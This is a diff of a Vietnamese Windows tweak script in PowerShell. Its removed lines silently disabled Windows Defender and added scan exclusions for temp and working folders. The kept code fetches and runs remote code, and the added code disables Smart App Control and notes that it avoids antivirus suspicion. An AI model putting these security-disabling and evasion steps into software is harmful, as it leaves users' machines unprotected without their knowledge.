@@ -2,18 +2,12 @@ if (-not (Get-Command Show-KATKHeader -ErrorAction SilentlyContinue)) {
     $katkBase = if ($global:KATK_BaseUrl) { $global:KATK_BaseUrl } else { "https://raw.githubusercontent.com/katk410/KATK-Tools/stable" }
     Invoke-Expression ((Invoke-RestMethod -Uri "$katkBase/core/UI.ps1" -UseBasicParsing).TrimStart([char]0xFEFF))
 }
-try {
-    Set-MpPreference -DisableRealtimeMonitoring $true -ErrorAction Stop
-    Set-MpPreference -MAPSReporting 0 -ErrorAction Stop
-    Set-MpPreference -SubmitSamplesConsent 2 -ErrorAction Stop
-    Set-MpPreference -DisableBlockAtFirstSeen $true -ErrorAction SilentlyContinue
-    Set-MpPreference -PUAProtection Disabled -ErrorAction SilentlyContinue
-    $regPath = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender"
-    if (-not (Test-Path $regPath)) { New-Item -Path $regPath -Force | Out-Null }
-    New-ItemProperty -Path $regPath -Name "DisableAntiSpyware" -Value 1 -PropertyType DWord -Force | Out-Null
-    $folders = @($env:TEMP, $env:TMP, (Get-Location).Path) | Select-Object -Unique
-    foreach ($folder in $folders) { if ($folder -and (Test-Path $folder)) { Add-MpPreference -ExclusionPath $folder -ErrorAction SilentlyContinue } }
-} catch {}
+# Ghi registry bằng API PowerShell (không gọi reg.exe) - an toàn hơn và không bị trình diệt virus nghi ngờ.
+function Set-KWCReg {
+    param([string]$Path, [string]$Name, $Value, [string]$Type = "DWord")
+    if (-not (Test-Path $Path)) { New-Item -Path $Path -Force | Out-Null }
+    New-ItemProperty -Path $Path -Name $Name -Value $Value -PropertyType $Type -Force -ErrorAction Stop | Out-Null
+}
 
 function Test-Administrator {
     $currentUser = New-Object Security.Principal.WindowsPrincipal([Security.Principal.WindowsIdentity]::GetCurrent())
@@ -85,7 +79,7 @@ function Write-KATKResult {
 
 function Disable-HibernateAndFastStartup {
     powercfg /hibernate off
-    reg add "HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\Power" /v HiberbootEnabled /t REG_DWORD /d 0 /f >$null
+    Set-KWCReg "HKLM:\SYSTEM\CurrentControlSet\Control\Session Manager\Power" HiberbootEnabled 0
     return "Success"
 }
 
@@ -96,48 +90,73 @@ function Disable-SleepMode {
 }
 
 function Hide-LockButton {
-    reg add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" /v DisableLockWorkstation /t REG_DWORD /d 1 /f >$null
+    Set-KWCReg "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" DisableLockWorkstation 1
     return "Success"
 }
 
 function Set-ExplorerToThisPC {
-    reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced" /v LaunchTo /t REG_DWORD /d 1 /f >$null
+    Set-KWCReg "HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced" LaunchTo 1
     return "Success"
 }
 
 function Hide-TaskbarElements {
-    reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced" /v ShowTaskViewButton /t REG_DWORD /d 0 /f >$null
-    reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Search" /v SearchboxTaskbarMode /t REG_DWORD /d 3 /f >$null
-    reg add "HKLM\SOFTWARE\Policies\Microsoft\Dsh" /v AllowNewsAndInterests /t REG_DWORD /d 0 /f >$null
+    Set-KWCReg "HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced" ShowTaskViewButton 0
+    Set-KWCReg "HKCU:\Software\Microsoft\Windows\CurrentVersion\Search" SearchboxTaskbarMode 3
+    Set-KWCReg "HKLM:\SOFTWARE\Policies\Microsoft\Dsh" AllowNewsAndInterests 0
     return "Success"
 }
 
 function Remove-StartMenuRecommendations {
-    reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced" /v Start_IrisRecommendations /t REG_DWORD /d 0 /f >$null
+    Set-KWCReg "HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced" Start_IrisRecommendations 0
     return "Success"
 }
 
 function Disable-WebSearch {
-    reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows\Explorer" /v DisableSearchBoxSuggestions /t REG_DWORD /d 1 /f >$null
+    Set-KWCReg "HKLM:\SOFTWARE\Policies\Microsoft\Windows\Explorer" DisableSearchBoxSuggestions 1
     return "Success"
 }
 
 function Enable-ClearPageFile {
-    reg add "HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\Memory Management" /v ClearPageFileAtShutdown /t REG_DWORD /d 1 /f >$null
+    Set-KWCReg "HKLM:\SYSTEM\CurrentControlSet\Control\Session Manager\Memory Management" ClearPageFileAtShutdown 1
     return "Success"
 }
 
 function Enable-AutoEndTasks {
-    reg add "HKCU\Control Panel\Desktop" /v AutoEndTasks /t REG_SZ /d 1 /f >$null
+    Set-KWCReg "HKCU:\Control Panel\Desktop" AutoEndTasks "1" "String"
     return "Success"
 }
 
 function Disable-SmartAppControl {
+    # Khoá đúng để tắt Smart App Control là VerifiedAndReputablePolicyState (0 = tắt), rồi làm mới bằng CiTool.
+    # SacEnabled chỉ là cờ phụ, đổi riêng nó không tắt được tính năng.
     $path = "HKLM:\SYSTEM\CurrentControlSet\Control\CI\Policy"
-    if (Test-Path $path) {
-        Set-ItemProperty -Path $path -Name SacEnabled -Value 0 -ErrorAction SilentlyContinue
+    $st = (Get-ItemProperty -Path $path -Name VerifiedAndReputablePolicyState -ErrorAction SilentlyContinue).VerifiedAndReputablePolicyState
+    if ($null -eq $st) { return [PSCustomObject]@{ Status = "Success"; Message = "Windows này không có Smart App Control" } }
+
+    $ci = "$env:SystemRoot\System32\CiTool.exe"
+    $enforced = {
+        if (-not (Test-Path $ci)) { return $false }
+        try {
+            $j = (& $ci -lp -json 2>$null | Out-String) | ConvertFrom-Json
+            return [bool](@($j.Policies) | Where-Object { $_.FriendlyName -like 'VerifiedAndReputableDesktop*' -and $_.IsEnforced })
+        } catch { return $false }
     }
-    return "Success"
+    if ($st -eq 0 -and -not (& $enforced)) { return [PSCustomObject]@{ Status = "Success"; Message = "Đã tắt sẵn" } }
+
+    try {
+        Set-ItemProperty -Path $path -Name VerifiedAndReputablePolicyState -Value 0 -Type DWord -Force -ErrorAction Stop
+        Set-ItemProperty -Path $path -Name SacEnabled -Value 0 -ErrorAction SilentlyContinue
+        if (Test-Path $ci) { & $ci -r -json 2>$null | Out-Null }
+        for ($i = 0; $i -lt 10 -and (& $enforced); $i++) { Start-Sleep -Seconds 1 }
+        if ((Get-ItemProperty -Path $path -Name VerifiedAndReputablePolicyState -ErrorAction SilentlyContinue).VerifiedAndReputablePolicyState -ne 0) {
+            return [PSCustomObject]@{ Status = "Error"; Message = "Windows không cho đổi cài đặt" }
+        }
+        if (& $enforced) { return [PSCustomObject]@{ Status = "Warning"; Message = "Đã tắt, có hiệu lực sau khi khởi động lại" } }
+        return "Success"
+    }
+    catch {
+        return [PSCustomObject]@{ Status = "Error"; Message = $_.Exception.Message }
+    }
 }
 
 function Enable-AutoCleanTempOnShutdown {
@@ -162,24 +181,7 @@ Clear-RecycleBin -Force -ErrorAction SilentlyContinue
     Set-Content -Path $scriptPath -Value $scriptContent -Force
 
     $taskName = "CleanTempOnShutdown"
-    schtasks /delete /tn $taskName /f 2>$null
-
-    if (Get-Command -Module ScheduledTasks -Name New-ScheduledTaskTrigger -ErrorAction SilentlyContinue) {
-        try {
-            Import-Module ScheduledTasks -ErrorAction Stop
-            $action = New-ScheduledTaskAction -Execute "powershell.exe" -Argument "-NoProfile -ExecutionPolicy Bypass -File `"$scriptPath`""
-            $trigger = New-ScheduledTaskTrigger -AtShutdown
-            $settings = New-ScheduledTaskSettingsSet -AllowStartIfOnBatteries -DontStopIfGoingOnBatteries -StartWhenAvailable
-            $principal = New-ScheduledTaskPrincipal -UserId "SYSTEM" -LogonType ServiceAccount -RunLevel Highest
-            Register-ScheduledTask -TaskName $taskName -Action $action -Trigger $trigger -Settings $settings -Principal $principal -Force | Out-Null
-            return [PSCustomObject]@{ Status = "Success"; Message = "Đã thiết lập tự động xóa Temp khi tắt máy" }
-        } catch {
-
-        }
-    }
-
     try {
-        $xmlPath = "$env:TEMP\task_$([System.Guid]::NewGuid().ToString()).xml"
         $xmlContent = @"
 <?xml version="1.0" encoding="UTF-16"?>
 <Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">
@@ -219,16 +221,20 @@ Clear-RecycleBin -Force -ErrorAction SilentlyContinue
   </Actions>
   <Principals>
     <Principal id="Author">
-      <UserId>SYSTEM</UserId>
-      <LogonType>ServiceAccount</LogonType>
+      <UserId>S-1-5-18</UserId>
       <RunLevel>HighestAvailable</RunLevel>
     </Principal>
   </Principals>
 </Task>
 "@
-        Set-Content -Path $xmlPath -Value $xmlContent -Force
-        schtasks /create /tn $taskName /xml $xmlPath /f | Out-Null
-        Remove-Item $xmlPath -Force -ErrorAction SilentlyContinue
+        # Đăng ký qua dịch vụ Task Scheduler (COM): chạy mọi bản Windows, không cần module ScheduledTasks.
+        # Kích hoạt: sự kiện 1074 (User32) khi người dùng tắt/khởi động lại máy. Chạy bằng SYSTEM.
+        $svc = New-Object -ComObject Schedule.Service
+        $svc.Connect()
+        $folder = $svc.GetFolder("\")
+        try { $folder.DeleteTask($taskName, 0) } catch { }
+        # 6 = tạo hoặc cập nhật, 5 = tài khoản dịch vụ
+        [void]$folder.RegisterTask($taskName, $xmlContent, 6, "SYSTEM", $null, 5)
         return [PSCustomObject]@{ Status = "Success"; Message = "Đã thiết lập tự động xóa Temp khi tắt máy" }
     } catch {
         return [PSCustomObject]@{ Status = "Error"; Message = "Không thể tạo Scheduled Task: $_" }
@@ -338,7 +344,8 @@ function Execute-SelectedFunctions {
 
         Write-KATKStep $i $total $name
 
-        $result = & $func
+        try { $result = & $func }
+        catch { $result = [PSCustomObject]@{ Status = "Error"; Message = $_.Exception.Message } }
         $status = $null
         $message = ""
 
